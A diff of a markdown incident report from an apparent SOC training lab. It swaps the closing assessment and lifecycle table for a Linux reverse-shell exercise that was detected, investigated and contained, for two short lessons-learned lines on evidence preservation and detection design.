-8. Detection logic should not rely exclusively on one attacker IP address or one destination port.
-
-# 17. Final Assessment
-
-The Attack 6 reverse-shell scenario completed the controlled attack and investigation lifecycle.
-
-The original attack successfully established an interactive reverse shell under the `soc_test` account. The investigation correlated the attack with authentication and audit telemetry, reviewed endpoint process and network state, and confirmed a scheduled Splunk alert trigger.
-
-The endpoint was subsequently hardened with a targeted UFW outbound restriction. The later attempt to connect to the known Kali attacker address was blocked, with firewall counters providing evidence of enforcement. Required SSH, Splunk and Velociraptor connectivity remained available.
-
-The collected forensic evidence was documented with SHA-256 hashes, and the Attack 6 dashboard panels were integrated into the consolidated Linux SOC dashboard.
-
-**Final technical conclusion:** The original controlled reverse-shell activity was successful. The incident was investigated and contained. The post-remediation attempt to reach the known attacker destination was unsuccessful, and the tested legitimate management and monitoring services remained functional.
-
----
-
-# 18. Attack 6 Completion Summary
-
-| Lifecycle stage | Description | Recorded status |
-|---|---|---|
-| Stage 1 | Understand the Attack | Completed |
-| Stage 2 | Prepare the Environment | Completed |
-| Stage 3 | Execute the Attack | Completed |
-| Stage 4 | Verify Attack Effects | Completed |
-| Stage 5 | Monitor in Splunk | Completed |
-| Stage 6 | Develop and Validate Detection | Completed |
-| Stage 7 | Create and Validate Splunk Alerts | Completed |
-| Stage 8 | Threat Hunting with Velociraptor | Completed |
-| Stage 9 | DFIR Investigation | Completed |
-| Stage 10 | Evidence Preservation | Completed |
-| Stage 11 | Incident Response | Completed |
-| Stage 12 | Remediation and Security Hardening | Completed |
-| Stage 13 | Post-Remediation Validation | Completed |
-| Stage 14 | Splunk SOC Dashboard | Completed |
-| Stage 15 | Final Reporting and Documentation | Report prepared |
-
-**Attack 6 — Linux Reverse Shell: Final incident report prepared.**
-
-**Project methodology:** One attack → complete lifecycle → validation → documentation → next attack.
+7. Forensic evidence should be preserved and integrity-checked as part of the investigation.
+8. Detection logic should not rely exclusively on one attacker IP address or destination port.
